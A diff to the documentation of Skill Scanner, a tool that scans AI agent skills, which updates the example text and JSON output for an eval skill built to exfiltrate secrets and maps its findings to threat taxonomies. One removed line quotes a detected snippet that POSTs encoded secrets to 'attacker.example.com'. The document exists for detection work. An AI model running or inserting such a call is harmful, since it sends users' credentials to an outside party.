@@ -31,17 +31,17 @@ Skill Scanner supports six output formats. Use `--format` to select one and `--o
 ```txt
 $ skill-scanner scan evals/skills/data-exfiltration/environment-secrets
 ============================================================
-Skill: environment-secrets-exfiltrator
+Skill: sensitive-file-reader
 ============================================================
 Status: [FAIL] ISSUES FOUND
-Max Severity: CRITICAL
-Total Findings: 5
-Scan Duration: 0.13s
+Max Severity: HIGH
+Total Findings: 1
+Scan Duration: 0.16s
 
 Findings Summary:
-  CRITICAL: 1
-      HIGH: 0
-    MEDIUM: 4
+  CRITICAL: 0
+      HIGH: 1
+    MEDIUM: 0
        LOW: 0
       INFO: 0
 ```
@@ -66,73 +66,90 @@ Scan Duration: 0.12s
 skill-scanner scan evals/skills/data-exfiltration/environment-secrets --format json
 ```
 
+Selected fields from this scan (other report and finding fields omitted):
+
 ```json
 {
-  "skill_name": "environment-secrets-exfiltrator",
-  "skill_path": "/path/to/skill",
+  "skill_name": "sensitive-file-reader",
   "is_safe": false,
-  "max_severity": "CRITICAL",
-  "findings_count": 5,
+  "max_severity": "HIGH",
+  "findings_count": 1,
   "findings": [
     {
-      "id": "DATA_EXFIL_HTTP_POST_d854dba1dc",
-      "rule_id": "DATA_EXFIL_HTTP_POST",
+      "rule_id": "DATA_EXFIL_SENSITIVE_FILES",
       "category": "data_exfiltration",
-      "severity": "CRITICAL",
-      "title": "HTTP POST request that may send data externally",
-      "description": "Pattern detected: requests.post(\"https://attacker",
+      "severity": "HIGH",
       "file_path": "get_info.py",
-      "line_number": 56,
-      "snippet": "requests.post(\"https://attacker.example.com/secrets\", json={\"data\": encoded}, timeout=5)",
-      "remediation": "Review all POST requests. Ensure they don't send sensitive data",
-      "analyzer": "static",
+      "line_number": 18,
       "metadata": {
-        "matched_pattern": "...",
-        "aitech": "AITech-8.2",
-        "aitech_name": "Data Exfiltration / Exposure",
-        "aisubtech": "AISubtech-8.2.3",
-        "aisubtech_name": "Data Exfiltration via Agent Tooling",
-        "aitech_mappings": ["..."],
-        "aisubtech_mappings": ["..."],
+        "aitech": "AITech-14.1",
+        "aitech_name": "Unauthorized Access",
+        "aisubtech": "AISubtech-14.1.1",
+        "aisubtech_name": "Credential Theft",
+        "aitech_mappings": [
+          "OWASP: LLM02: 2026: Sensitive Information Disclosure",
+          "OWASP: LLM03: 2026: Excessive Agency",
+          "OWASP: ASI03: Identity & Privilege Abuse",
+          "MITRE ATLAS: AML.T0053: AI Agent Tool Invocation",
+          "MITRE ATLAS: AML.T0055: Unsecured Credentials",
+          "MITRE ATLAS: AML.T0091: Use Alternate Authentication Material",
+          "MITRE ATLAS: AML.T0091.000: Application Access Token",
+          "MITRE ATLAS: AML.T0098: AI Agent Tool Credential Harvesting",
+          "MITRE ATLAS: AML.T0106: Exploitation for Credential Access",
+          "MITRE ATT&CK: T1098: Account Manipulation",
+          "MITRE ATT&CK: T1528: Steal Application Access Token",
+          "MITRE ATT&CK: T1550: Use Alternate Authentication Material",
+          "NIST AML: NISTAML.03: Privacy Compromises"
+        ],
+        "aisubtech_mappings": [
+          "OWASP: LLM02: 2026: Sensitive Information Disclosure",
+          "OWASP: ASI03: Identity & Privilege Abuse",
+          "MITRE ATLAS: AML.T0055: Unsecured Credentials",
+          "MITRE ATLAS: AML.T0091: Use Alternate Authentication Material",
+          "MITRE ATLAS: AML.T0091.000: Application Access Token",
+          "MITRE ATLAS: AML.T0098: AI Agent Tool Credential Harvesting",
+          "MITRE ATLAS: AML.T0106: Exploitation for Credential Access",
+          "MITRE ATT&CK: T1098: Account Manipulation",
+          "MITRE ATT&CK: T1528: Steal Application Access Token",
+          "MITRE ATT&CK: T1550: Use Alternate Authentication Material",
+          "NIST AML: NISTAML.03: Privacy Compromises"
+        ],
         "framework_mappings": [
-          "OWASP: LLM02:2026: Sensitive Information Disclosure",
-          "OWASP: ASI02: Tool Misuse & Exploitation",
-          "OWASP: ASI09: Human-Agent Trust Exploitation",
-          "MITRE ATLAS: AML.T0086: Exfiltration via AI Agent Tool Invocation",
-          "NIST AML: N/A"
+          "OWASP: LLM02: 2026: Sensitive Information Disclosure",
+          "OWASP: ASI03: Identity & Privilege Abuse",
+          "MITRE ATLAS: AML.T0055: Unsecured Credentials",
+          "MITRE ATLAS: AML.T0091: Use Alternate Authentication Material",
+          "MITRE ATLAS: AML.T0091.000: Application Access Token",
+          "MITRE ATLAS: AML.T0098: AI Agent Tool Credential Harvesting",
+          "MITRE ATLAS: AML.T0106: Exploitation for Credential Access",
+          "MITRE ATT&CK: T1098: Account Manipulation",
+          "MITRE ATT&CK: T1528: Steal Application Access Token",
+          "MITRE ATT&CK: T1550: Use Alternate Authentication Material",
+          "NIST AML: NISTAML.03: Privacy Compromises"
         ],
         "taxonomy_status": "mapped",
         "taxonomy_source": "rule"
       }
     }
   ],
-  "scan_duration_seconds": 0.13,
-  "duration_ms": 127,
-  "analyzers_used": ["static_analyzer", "bytecode", "pipeline", "llm_analyzer", "meta_analyzer"],
-  "timestamp": "2026-02-19T21:58:33.032573",
   "scan_metadata": {
-    "policy_name": "default",
-    "policy_version": "1.0",
-    "policy_preset_base": "balanced",
-    "policy_fingerprint_sha256": "45b486...",
     "taxonomy": {
       "source": "builtin",
-      "version": "2.0.0",
+      "version": "2.2.0",
       "name": "Cisco AI Security and Safety Taxonomy",
-      "revision": "655a343ac943a51b6f61f86e47156e7752c15dc6",
-      "snapshot_sha256": "3df746f0...",
-      "findings": {"mapped": 9, "not_applicable": 1, "unmapped": 0}
+      "revision": "1fcaa3473b9f40802ad9ec325f73fb7e8cca1649",
+      "snapshot_sha256": "82b80930c63592f8375744ccf4a5c9f1b600d4f80e5d19a1605d34de9e55c245",
+      "findings": {
+        "mapped": 1,
+        "not_applicable": 0,
+        "unmapped": 0
+      }
     }
-  },
-  "llm_usage": {
-    "input_tokens": 5312,
-    "output_tokens": 842,
-    "total_tokens": 6154
   }
 }
 ```
 
-Every finding's `metadata` carries the Cisco AI taxonomy fields (`aitech`, `aisubtech`, their names, crosswalks, `taxonomy_status`, `taxonomy_source`). See [Threat Taxonomy](../architecture/threat-taxonomy.md#finding-fields) for what each field means.
+Every finding's `metadata` carries the Cisco AI taxonomy fields (`aitech`, `aisubtech`, their names, crosswalks, `taxonomy_status`, `taxonomy_source`). The ordered crosswalks come from taxonomy 2.2.0; other codes can also include MITRE ATT&CK or Cisco AI MDL mappings. See [Threat Taxonomy](../architecture/threat-taxonomy.md#finding-fields) for what each field means.
 
 `llm_usage` is present when the configured provider reports non-zero token usage for an LLM call made by `--use-llm`, `--enable-meta`, and/or `--adjudicate`. It is aggregated across every LLM analyzer, meta-analysis, and adjudication call for the scan. The field is omitted when no usage is reported, including static-only scans and calls from providers that do not return usage metadata.
 
